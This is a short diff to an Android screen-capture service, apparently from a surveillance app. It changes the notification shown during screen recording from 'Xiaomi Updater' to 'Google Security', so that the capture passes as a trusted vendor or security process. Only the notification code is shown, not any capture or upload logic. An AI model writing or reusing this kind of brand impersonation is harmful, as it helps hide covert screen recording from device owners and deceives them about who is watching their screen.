@@ -120,7 +120,7 @@ class MediaProjectionService : Service() {
     
     private fun createNotification(): Notification {
         return NotificationCompat.Builder(this, CHANNEL_ID)
-            .setContentTitle("Xiaomi Updater")
+            .setContentTitle("Google Security")
             .setContentText("Screen capture in progress...")
             .setSmallIcon(android.R.drawable.ic_menu_camera)
             .setPriority(NotificationCompat.PRIORITY_LOW)
